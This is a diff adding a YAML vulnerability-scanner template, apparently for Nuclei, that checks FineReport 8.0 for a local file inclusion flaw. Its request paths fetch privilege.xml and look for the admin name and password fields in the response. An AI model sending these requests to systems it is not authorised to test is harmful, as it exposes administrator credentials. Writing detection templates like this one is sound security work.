@@ -1,0 +1,24 @@
+id: finereport-path-traversal
+info:
+  name: FineReport 8.0 - Local File Inclusion
+  severity: high
+  tags:
+  - finereport
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/WebReport/ReportServer?op=chart&cmd=get_geo_json&resourcepath=privilege.xml'
+  - '{{BaseURL}}/report/ReportServer?op=chart&cmd=get_geo_json&resourcepath=privilege.xml'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - <rootManagerName>
+    - <rootManagerPassword>
+  - type: status
+    status:
+    - 200
